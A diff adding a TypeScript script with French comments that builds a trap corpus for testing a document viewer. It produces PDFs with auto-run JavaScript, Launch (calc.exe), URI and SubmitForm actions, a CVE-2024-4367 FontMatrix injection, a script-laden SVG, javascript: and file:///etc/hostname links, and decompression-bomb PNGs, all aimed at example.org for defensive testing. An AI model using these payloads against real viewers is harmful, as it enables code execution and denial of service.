@@ -1,0 +1,567 @@
+// Corpus piégé et fichiers d'essai de la visionneuse (D-96, tâche 17). Tout est produit ici, sans dépendance et
+// sans binaire commité : les parcours E2E importent ces fonctions, et `pnpm exec tsx tools/compat/viewer/build.ts
+// <dossier>` écrit les mêmes fichiers pour la grille manuelle (docs/compat/visionneuse.md).
+//
+// Les charges piégées sont inertes : au pire une boîte de dialogue ou une demande vers `example.org`, qui ne
+// prouvent qu'une chose, l'absence de blocage.
+import { createHash, randomBytes } from 'node:crypto';
+import { mkdirSync, writeFileSync } from 'node:fs';
+import { join } from 'node:path';
+import { pathToFileURL } from 'node:url';
+import { crc32, deflateSync } from 'node:zlib';
+
+/** Hôte que désignent toutes les charges : réservé à la documentation (RFC 2606), jamais contacté. */
+export const TRAP_HOST = 'https://example.org';
+
+const latin1 = (text: string) => Buffer.from(text, 'latin1');
+
+// --- PDF ---
+
+/** Corps d'un objet : un dictionnaire, ou un flux (entrées du dictionnaire sans `/Length`, et octets). */
+type PdfObject = string | { dict: string; data: Buffer };
+
+interface PdfOptions {
+  /** Entrées ajoutées au catalogue. */
+  catalog?: string;
+  /** Mot de passe d'ouverture : chiffrement standard, révision 3, RC4 128 bits. */
+  password?: string;
+}
+
+/** Objets 1 (catalogue) et 2 (arbre des pages) posés ici ; `pages` et `objects` sont numérotés à partir de 3. */
+function pdfDocument(pages: number[], objects: PdfObject[], options: PdfOptions = {}): Buffer {
+  const all: PdfObject[] = [
+    `<< /Type /Catalog /Pages 2 0 R ${options.catalog ?? ''} >>`,
+    `<< /Type /Pages /Count ${String(pages.length)} /Kids [${pages.map((n) => `${String(n)} 0 R`).join(' ')}] >>`,
+    ...objects,
+  ];
+  const id = createHash('md5').update(randomBytes(16)).digest();
+  let crypt: { key: Buffer; dict: string } | null = null;
+  if (options.password !== undefined) crypt = encryption(options.password, id);
+
+  const parts: Buffer[] = [latin1('%PDF-1.7\n%\xe2\xe3\xcf\xd3\n')];
+  const offsets: number[] = [];
+  let length = parts[0]?.length ?? 0;
+  const push = (part: Buffer) => {
+    parts.push(part);
+    length += part.length;
+  };
+  const write = (number: number, body: PdfObject, encrypted: boolean) => {
+    offsets[number] = length;
+    push(latin1(`${String(number)} 0 obj\n`));
+    if (typeof body === 'string') push(latin1(body));
+    else {
+      // Seuls les flux sont chiffrés : le document protégé n'a aucune chaîne.
+      const data = encrypted && crypt ? rc4(objectKey(crypt.key, number), body.data) : body.data;
+      push(latin1(`<< ${body.dict} /Length ${String(data.length)} >>\nstream\n`));
+      push(data);
+      push(latin1('\nendstream'));
+    }
+    push(latin1('\nendobj\n'));
+  };
+  all.forEach((body, i) => {
+    write(i + 1, body, true);
+  });
+  if (crypt) write(all.length + 1, crypt.dict, false);
+
+  const xref = length;
+  const size = offsets.length;
+  push(latin1(`xref\n0 ${String(size)}\n0000000000 65535 f \n`));
+  for (let i = 1; i < size; i += 1) {
+    push(latin1(`${String(offsets[i] ?? 0).padStart(10, '0')} 00000 n \n`));
+  }
+  const hex = id.toString('hex');
+  push(
+    latin1(
+      `trailer\n<< /Size ${String(size)} /Root 1 0 R /ID [<${hex}> <${hex}>]` +
+        `${crypt ? ` /Encrypt ${String(all.length + 1)} 0 R` : ''} >>\nstartxref\n${String(xref)}\n%%EOF\n`,
+    ),
+  );
+  return Buffer.concat(parts);
+}
+
+// Algorithmes 2, 3, 5 et 1 de la norme (ISO 32000-1, 7.6).
+const PADDING = Buffer.from(
+  '28bf4e5e4e758a4164004e56fffa01082e2e00b6d0683e802f0ca9fe6453697a',
+  'hex',
+);
+const md5 = (...data: Buffer[]) => createHash('md5').update(Buffer.concat(data)).digest();
+
+function rc4(key: Buffer, data: Buffer): Buffer {
+  const s = Uint8Array.from({ length: 256 }, (_, i) => i);
+  const swap = (a: number, b: number) => {
+    const t = s[a] ?? 0;
+    s[a] = s[b] ?? 0;
+    s[b] = t;
+  };
+  for (let i = 0, j = 0; i < 256; i += 1) {
+    j = (j + (s[i] ?? 0) + (key[i % key.length] ?? 0)) & 255;
+    swap(i, j);
+  }
+  const out = Buffer.alloc(data.length);
+  for (let n = 0, i = 0, j = 0; n < data.length; n += 1) {
+    i = (i + 1) & 255;
+    j = (j + (s[i] ?? 0)) & 255;
+    swap(i, j);
+    out[n] = (data[n] ?? 0) ^ (s[((s[i] ?? 0) + (s[j] ?? 0)) & 255] ?? 0);
+  }
+  return out;
+}
+
+const xorKey = (key: Buffer, value: number) => Buffer.from(key.map((b) => b ^ value));
+const rc4Rounds = (key: Buffer, data: Buffer) => {
+  let out = data;
+  for (let i = 0; i < 20; i += 1) out = rc4(xorKey(key, i), out);
+  return out;
+};
+
+function encryption(password: string, id: Buffer): { key: Buffer; dict: string } {
+  const padded = Buffer.concat([latin1(password), PADDING]).subarray(0, 32);
+  let ownerKey = md5(padded);
+  for (let i = 0; i < 50; i += 1) ownerKey = md5(ownerKey);
+  const owner = rc4Rounds(ownerKey, padded);
+  const permissions = Buffer.alloc(4);
+  permissions.writeInt32LE(-4);
+  let key = md5(padded, owner, permissions, id);
+  for (let i = 0; i < 50; i += 1) key = md5(key);
+  const user = Buffer.concat([rc4Rounds(key, md5(PADDING, id)), Buffer.alloc(16)]);
+  return {
+    key,
+    dict:
+      `<< /Filter /Standard /V 2 /R 3 /Length 128 /P -4 ` +
+      `/O <${owner.toString('hex')}> /U <${user.toString('hex')}> >>`,
+  };
+}
+
+function objectKey(key: Buffer, number: number): Buffer {
+  const suffix = Buffer.alloc(5);
+  suffix.writeUIntLE(number, 0, 3);
+  return md5(key, suffix);
+}
+
+const HELVETICA = '<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>';
+
+const textStream = (lines: string[]): PdfObject => ({
+  dict: '',
+  data: latin1(
+    lines.map((line, i) => `BT /F1 24 Tf 40 ${String(760 - i * 40)} Td (${line}) Tj ET`).join('\n'),
+  ),
+});
+
+const pageDict = (contents: number, font: number, extra = '') =>
+  `<< /Type /Page /Parent 2 0 R /MediaBox [0 0 595 842] /Contents ${String(contents)} 0 R ` +
+  `/Resources << /Font << /F1 ${String(font)} 0 R >> >> ${extra} >>`;
+
+interface OnePage extends PdfOptions {
+  lines: string[];
+  /** Entrées ajoutées à la page (`/Annots`, `/AA`). */
+  page?: string;
+  font?: string;
+  /** Objets numérotés à partir de 6. */
+  extra?: PdfObject[];
+}
+
+function onePagePdf({ lines, page, font, extra = [], ...options }: OnePage): Buffer {
+  return pdfDocument(
+    [3],
+    [pageDict(4, 5, page), textStream(lines), font ?? HELVETICA, ...extra],
+    options,
+  );
+}
+
+/** Texte de la page `n` de `twelvePagesPdf` et de `largePdf`. */
+export const pageText = (n: number) => `Page ${String(n)} du corpus`;
+
+export function twelvePagesPdf(): Buffer {
+  const count = 12;
+  const font = 3 + count * 2;
+  const objects: PdfObject[] = [];
+  for (let n = 1; n <= count; n += 1) {
+    objects.push(pageDict(objects.length + 4, font), textStream([pageText(n)]));
+  }
+  objects.push(HELVETICA);
+  return pdfDocument(
+    Array.from({ length: count }, (_, i) => 3 + i * 2),
+    objects,
+  );
+}
+
+/**
+ * Au moins 50 Mio : les pages 2 à 11 portent chacune une image de bruit non compressée. Les dictionnaires des
+ * pages sont en tête et les images ensuite : ouvrir le document et dessiner la page 1 ne demande que le début et
+ * la fin du fichier (pdf.js lit tous les dictionnaires jusqu'à la dernière page avant de l'ouvrir).
+ */
+export function largePdf(): Buffer {
+  const count = 12;
+  const side = 1330;
+  const font = 3;
+  const contents = 4 + count;
+  const image = contents + count;
+  const illustrated = (n: number) => n > 1 && n < count;
+  const numbers = Array.from({ length: count }, (_, i) => i + 1);
+  return pdfDocument(
+    numbers.map((n) => 3 + n),
+    [
+      HELVETICA,
+      ...numbers.map((n) => {
+        const page = pageDict(contents + n - 1, font);
+        if (!illustrated(n)) return page;
+        const xobject = `/XObject << /Im ${String(image + n - 2)} 0 R >>`;
+        return page.replace('/Resources << ', `/Resources << ${xobject} `);
+      }),
+      ...numbers.map((n) => ({
+        dict: '',
+        data: latin1(
+          (illustrated(n) ? 'q 515 0 0 515 40 100 cm /Im Do Q ' : '') +
+            `BT /F1 24 Tf 40 760 Td (${pageText(n)}) Tj ET`,
+        ),
+      })),
+      ...numbers.filter(illustrated).map(() => ({
+        dict:
+          `/Type /XObject /Subtype /Image /Width ${String(side)} /Height ${String(side)} ` +
+          '/ColorSpace /DeviceRGB /BitsPerComponent 8',
+        data: randomBytes(side * side * 3),
+      })),
+    ],
+  );
+}
+
+export const PDF_PASSWORD = 'sesame';
+
+export function protectedPdf(): Buffer {
+  return onePagePdf({ lines: ['Document protege'], password: PDF_PASSWORD });
+}
+
+/** JavaScript à l'ouverture, au niveau du document et de la page. */
+export function javaScriptPdf(): Buffer {
+  const script = `app.alert\\('piege'\\); app.launchURL\\('${TRAP_HOST}/js', true\\); this.submitForm\\('${TRAP_HOST}/js-submit'\\);`;
+  return onePagePdf({
+    lines: ['Piege : JavaScript'],
+    catalog: `/OpenAction 6 0 R /Names << /JavaScript << /Names [(a) 6 0 R] >> >>`,
+    page: '/AA << /O 6 0 R >>',
+    extra: [`<< /Type /Action /S /JavaScript /JS (${script}) >>`],
+  });
+}
+
+export function launchPdf(): Buffer {
+  return onePagePdf({
+    lines: ['Piege : Launch'],
+    catalog: '/OpenAction << /Type /Action /S /Launch /F (calc.exe) /NewWindow true >>',
+    page: `/AA << /O << /S /Launch /F (${TRAP_HOST}/launch) >> >>`,
+  });
+}
+
+/**
+ * Les liens de `uriPdf`, de haut en bas. Seuls `https` et `mailto` doivent mener quelque part : pdf.js laisse
+ * passer `ftp` et `tel` (la page les désarme), et ne fait aucun lien de `javascript` ni de `file`.
+ */
+export const LINKS = {
+  web: `${TRAP_HOST}/lien`,
+  mail: 'mailto:personne@example.org',
+  ftp: 'ftp://example.org/fichier',
+  phone: 'tel:+33123456789',
+  script: "javascript:alert('piege')",
+  file: 'file:///etc/hostname',
+} as const;
+
+/** `/URI` automatique (ouverture et page), puis des liens qui ne doivent agir qu'au clic, s'ils agissent. */
+export function uriPdf(): Buffer {
+  const action = (uri: string) =>
+    `<< /Type /Action /S /URI /URI (${uri.replaceAll(/[()]/g, '\\$&')}) >>`;
+  const link = (uri: string, i: number) =>
+    `<< /Type /Annot /Subtype /Link /Rect [40 ${String(690 - i * 60)} 400 ${String(730 - i * 60)}] ` +
+    `/Border [0 0 1] /A ${action(uri)} >>`;
+  const uris = Object.values(LINKS);
+  return onePagePdf({
+    lines: ['Piege : URI'],
+    catalog: `/OpenAction ${action(`${TRAP_HOST}/auto`)}`,
+    page:
+      `/AA << /O ${action(`${TRAP_HOST}/auto-page`)} >> ` +
+      `/Annots [${uris.map((_, i) => `${String(6 + i)} 0 R`).join(' ')}]`,
+    extra: uris.map(link),
+  });
+}
+
+/** Formulaire envoyé à l'ouverture. */
+export function submitFormPdf(): Buffer {
+  const submit = `<< /Type /Action /S /SubmitForm /F << /FS /URL /F (${TRAP_HOST}/submit) >> /Flags 4 >>`;
+  return onePagePdf({
+    lines: ['Piege : SubmitForm'],
+    catalog: `/OpenAction ${submit} /AcroForm << /Fields [6 0 R] >>`,
+    page: `/AA << /O ${submit} >> /Annots [6 0 R]`,
+    extra: [
+      '<< /Type /Annot /Subtype /Widget /FT /Tx /T (secret) /V (valeur) /Rect [40 640 300 670] /P 3 0 R >>',
+    ],
+  });
+}
+
+/** Fichier incorporé, dans l'arbre des noms et en annotation de pièce jointe. */
+export function attachmentPdf(): Buffer {
+  return onePagePdf({
+    lines: ['Piege : fichier incorpore'],
+    catalog: '/Names << /EmbeddedFiles << /Names [(piege.html) 6 0 R] >> >>',
+    page: '/Annots [8 0 R]',
+    extra: [
+      '<< /Type /Filespec /F (piege.html) /EF << /F 7 0 R >> >>',
+      {
+        dict: '/Type /EmbeddedFile /Subtype /text#2Fhtml',
+        data: latin1("<script>alert('piege')</script>"),
+      },
+      '<< /Type /Annot /Subtype /FileAttachment /Rect [40 640 70 670] /FS 6 0 R >>',
+    ],
+  });
+}
+
+/** CVE-2024-4367 : une chaîne dans `/FontMatrix`, évaluée comme du code par pdf.js avant 4.2.67. */
+export function fontMatrixPdf(): Buffer {
+  return onePagePdf({
+    lines: ['Piege : police'],
+    font:
+      '<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica ' +
+      "/FontMatrix [1 0 0 1 0 (1\\); alert\\('piege')] >>",
+  });
+}
+
+/** Image JPEG 2000 (64 × 64, rouge sur bleu), encodée une fois avec OpenJPEG 2.5.4. */
+export function jpeg2000Image(): Buffer {
+  return Buffer.from(
+    'AAAADGpQICANCocKAAAAFGZ0eXBqcDIgAAAAAGpwMiAAAAAtanAyaAAAABZpaGRyAAAAQAAAAEAAAwcHAAAAAAAPY29scgEAAAAAABAAAAFVanAyY/9P/1EALwAAAAAAQAAAAEAAAAAAAAAAAAAAAEAAAABAAAAAAAAAAAAAAwcBAQcBAQcBAf9SAAwAAAABAAUEBAAB/1wAE0BASEhQSEhQSEhQSEhQSEhQ/2QAJQABQ3JlYXRlZCBieSBPcGVuSlBFRyB2ZXJzaW9uIDIuNS40/5AACgAAAAAAzgAB/5PPtBQDkZjad9+AEAiQ34AoBqAnq5+j7QUAAHxKmX+Ao+0FAAmmQLSHo+0IAA8mgDgO+ERzgKPtCAAMdng4DvhEc6PtDgADhMf3DAIto+RQgXKVH4Cj7Q4AANS/9wwCLaPkUIFylXej7RMAZq5Eynt7dSFeEhB8UDAtMKqIP4Cj7RMAZ2qq5T29upCvCQg+KBgWoFVXB6PtEQDENkqeiYPcyoAAGEhKe1Iwj4Cj7REAxDDqjomD3MqAABhISntSMI//2Q==',
+    'base64',
+  );
+}
+
+/** La même image dans une page de PDF (`/JPXDecode`), agrandie à 400 points. */
+export function jpeg2000Pdf(): Buffer {
+  return pdfDocument(
+    [3],
+    [
+      pageDict(4, 5).replace('/Resources << ', '/Resources << /XObject << /Im 6 0 R >> '),
+      { dict: '', data: latin1('q 400 0 0 400 100 200 cm /Im Do Q') },
+      HELVETICA,
+      {
+        dict: '/Type /XObject /Subtype /Image /Width 64 /Height 64 /Filter /JPXDecode',
+        data: jpeg2000Image(),
+      },
+    ],
+  );
+}
+
+/** AVIF (64 × 64, rouge sur bleu) : une trame AV1 encodée une fois par Chromium (WebCodecs), mise en boîtes. */
+export function avifImage(): Buffer {
+  return Buffer.from(
+    'AAAAHGZ0eXBhdmlmAAAAAGF2aWZtaWYxbWlhZgAAANJtZXRhAAAAAAAAACFoZGxyAAAAAAAAAABwaWN0AAAAAAAAAAAAAAAAAAAAAA5waXRtAAAAAAABAAAAHmlsb2MAAAAARAAAAQABAAAAAQAAAPYAAAA5AAAAI2lpbmYAAAAAAAEAAAAVaW5mZQIAAAAAAQAAYXYwMQAAAABWaXBycAAAADhpcGNvAAAAFGlzcGUAAAAAAAAAQAAAAEAAAAAQcGl4aQAAAAADCAgIAAAADGF2MUOBAAwAAAAAFmlwbWEAAAAAAAAAAQABAwECgwAAAEFtZGF0EgAKDAAAAAKv/4A0QENAYTInEEoACCCCEAAgtFrMmQDqNrwnKHCS3wrrAfQRBjVgv8TA1Bs2vaD0',
+    'base64',
+  );
+}
+
+// --- SVG ---
+
+/** Script, `foreignObject` et image distante : jamais affiché, ni sous son nom ni renommé `.png`. */
+export function svgImage(): Buffer {
+  return Buffer.from(
+    `<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" width="200" height="200" onload="alert('piege')">
+  <script>alert('piege'); fetch('${TRAP_HOST}/svg-script')</script>
+  <image href="${TRAP_HOST}/pixel.png" width="10" height="10"/>
+  <foreignObject width="100" height="100">
+    <iframe xmlns="http://www.w3.org/1999/xhtml" src="${TRAP_HOST}/foreign"></iframe>
+  </foreignObject>
+</svg>
+`,
+  );
+}
+
+// --- JPEG avec orientation EXIF ---
+
+/**
+ * Niveaux de gris des quatre quarts, tels qu'ils sont **enregistrés** : haut gauche, haut droit, bas gauche, bas
+ * droit. Avec l'orientation 6 (quart de tour horaire), l'affichage lit : bas gauche, haut gauche, bas droit,
+ * haut droit.
+ */
+export const EXIF_STORED = { width: 160, height: 96, levels: [30, 90, 160, 220] } as const;
+export const EXIF_SHOWN = [160, 30, 220, 90] as const;
+
+/** JPEG de base en niveaux de gris, à blocs unis : table de quantification à 1, coefficient continu seul. */
+export function exifJpeg(): Buffer {
+  const { width, height, levels } = EXIF_STORED;
+  const segment = (marker: number, body: Buffer) => {
+    const head = Buffer.from([0xff, marker, 0, 0]);
+    head.writeUInt16BE(body.length + 2, 2);
+    return Buffer.concat([head, body]);
+  };
+  // TIFF « II » : un seul champ, Orientation (0x0112) = 6.
+  const exif = Buffer.concat([
+    latin1('Exif\0\0II*\0'),
+    Buffer.from([8, 0, 0, 0, 1, 0, 0x12, 1, 3, 0, 1, 0, 0, 0, 6, 0, 0, 0, 0, 0, 0, 0]),
+  ]);
+  const bits: number[] = [];
+  const put = (value: number, length: number) => {
+    for (let i = length - 1; i >= 0; i -= 1) bits.push((value >> i) & 1);
+  };
+  let previous = 0;
+  for (let y = 0; y < height / 8; y += 1) {
+    for (let x = 0; x < width / 8; x += 1) {
+      const level = levels[(y < height / 16 ? 0 : 2) + (x < width / 16 ? 0 : 1)] ?? 0;
+      const dc = 8 * (level - 128);
+      const diff = dc - previous;
+      previous = dc;
+      const size = diff === 0 ? 0 : Math.abs(diff).toString(2).length;
+      put(size, 4); // douze catégories, toutes sur 4 bits
+      if (size > 0) put(diff > 0 ? diff : diff + (1 << size) - 1, size);
+      put(0, 1); // fin de bloc
+    }
+  }
+  while (bits.length % 8 !== 0) bits.push(1);
+  const scan: number[] = [];
+  for (let i = 0; i < bits.length; i += 8) {
+    const byte = bits.slice(i, i + 8).reduce((a, b) => a * 2 + b, 0);
+    scan.push(byte);
+    if (byte === 0xff) scan.push(0);
+  }
+  const table = (kind: number, lengths: number[], symbols: number[]) =>
+    Buffer.from([kind, ...Array.from({ length: 16 }, (_, i) => lengths[i] ?? 0), ...symbols]);
+  return Buffer.concat([
+    Buffer.from([0xff, 0xd8]),
+    segment(0xe1, exif),
+    segment(0xdb, Buffer.from([0, ...new Array<number>(64).fill(1)])),
+    segment(0xc0, Buffer.from([8, 0, height, 0, width, 1, 1, 0x11, 0])),
+    segment(0xc4, table(0x00, [0, 0, 0, 12], [0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11])),
+    segment(0xc4, table(0x10, [1], [0])),
+    segment(0xda, Buffer.from([1, 1, 0x00, 0, 63, 0])),
+    Buffer.from(scan),
+    Buffer.from([0xff, 0xd9]),
+  ]);
+}
+
+// --- GIF animé ---
+
+/** Deux images de 40 × 40, rouge puis bleue, une demi-seconde chacune, en boucle. */
+export function animatedGif(): Buffer {
+  const side = 40;
+  const le16 = (n: number) => [n & 255, n >> 8];
+  const frame = (color: number) => {
+    // LZW sans compression : un code d'effacement toutes les deux valeurs garde des codes de 3 bits.
+    const codes: number[] = [];
+    for (let i = 0; i < side * side; i += 2) codes.push(4, color, color);
+    codes.push(5);
+    const bytes: number[] = [];
+    let buffer = 0;
+    let filled = 0;
+    for (const code of codes) {
+      buffer |= code << filled;
+      filled += 3;
+      while (filled >= 8) {
+        bytes.push(buffer & 255);
+        buffer >>= 8;
+        filled -= 8;
+      }
+    }
+    if (filled > 0) bytes.push(buffer & 255);
+    const blocks: number[] = [];
+    for (let i = 0; i < bytes.length; i += 255) {
+      const block = bytes.slice(i, i + 255);
+      blocks.push(block.length, ...block);
+    }
+    return Buffer.from([
+      0x21,
+      0xf9,
+      4,
+      0,
+      ...le16(50),
+      0,
+      0,
+      0x2c,
+      0,
+      0,
+      0,
+      0,
+      ...le16(side),
+      ...le16(side),
+      0,
+      2,
+      ...blocks,
+      0,
+    ]);
+  };
+  return Buffer.concat([
+    latin1('GIF89a'),
+    // Palette globale de 4 couleurs : rouge, bleu, noir, blanc.
+    Buffer.from([...le16(side), ...le16(side), 0x81, 0, 0]),
+    Buffer.from([255, 0, 0, 0, 0, 255, 0, 0, 0, 255, 255, 255]),
+    Buffer.from([0x21, 0xff, 11]),
+    latin1('NETSCAPE2.0'),
+    Buffer.from([3, 1, 0, 0, 0]),
+    frame(0),
+    frame(1),
+    Buffer.from([0x3b]),
+  ]);
+}
+
+// --- PNG ---
+
+function png(width: number, height: number, depth: number, color: number, rows: Buffer): Buffer {
+  const chunk = (type: string, data: Buffer) => {
+    const length = Buffer.alloc(4);
+    length.writeUInt32BE(data.length);
+    const body = Buffer.concat([latin1(type), data]);
+    const crc = Buffer.alloc(4);
+    crc.writeUInt32BE(crc32(body));
+    return Buffer.concat([length, body, crc]);
+  };
+  const header = Buffer.alloc(13);
+  header.writeUInt32BE(width, 0);
+  header.writeUInt32BE(height, 4);
+  header.set([depth, color, 0, 0, 0], 8);
+  return Buffer.concat([
+    Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]),
+    chunk('IHDR', header),
+    chunk('IDAT', deflateSync(rows, { level: 9 })),
+    chunk('IEND', Buffer.alloc(0)),
+  ]);
+}
+
+/**
+ * PNG d'un bit par pixel, tout noir : 20 000 × 20 000 tient en quelques dizaines de Kio et vaut 400 mégapixels
+ * une fois décodé. Attention : au réglage actuel, ce fichier fait tuer `clamd` faute de mémoire (tâche 17).
+ */
+export function giantPng(side = 20_000): Buffer {
+  return png(side, side, 1, 0, Buffer.alloc((1 + Math.ceil(side / 8)) * side));
+}
+
+/** Image grise plus grande qu'un écran : « Taille réelle » a alors un sens. */
+export function largeImage(width = 1600, height = 2400): Buffer {
+  const rows = Buffer.alloc((1 + width) * height, 0x80);
+  for (let y = 0; y < height; y += 1) rows[y * (1 + width)] = 0;
+  return png(width, height, 8, 0, rows);
+}
+
+// --- Écriture sur disque ---
+
+export const CORPUS: Readonly<Record<string, () => Buffer>> = {
+  'douze-pages.pdf': twelvePagesPdf,
+  'gros-50-mio.pdf': largePdf,
+  'protege.pdf': protectedPdf,
+  'piege-javascript.pdf': javaScriptPdf,
+  'piege-launch.pdf': launchPdf,
+  'piege-uri.pdf': uriPdf,
+  'piege-submitform.pdf': submitFormPdf,
+  'piege-fichier-incorpore.pdf': attachmentPdf,
+  'piege-police-cve-2024-4367.pdf': fontMatrixPdf,
+  'jpeg2000.pdf': jpeg2000Pdf,
+  'image.jp2': jpeg2000Image,
+  'image.avif': avifImage,
+  'piege.svg': svgImage,
+  'piege-svg-renomme.png': svgImage,
+  'orientation-exif-6.jpg': exifJpeg,
+  'anime.gif': animatedGif,
+  'geant-20000.png': () => giantPng(),
+  'geant-10100.png': () => giantPng(10_100),
+  'grande.png': () => largeImage(),
+};
+
+if (import.meta.url === pathToFileURL(process.argv[1] ?? '').href) {
+  const out = process.argv[2];
+  if (out === undefined) throw new Error('usage : build.ts <dossier>');
+  mkdirSync(out, { recursive: true });
+  for (const [name, make] of Object.entries(CORPUS)) writeFileSync(join(out, name), make());
+  console.log(`${String(Object.keys(CORPUS).length)} fichiers écrits dans ${out}`);
+}
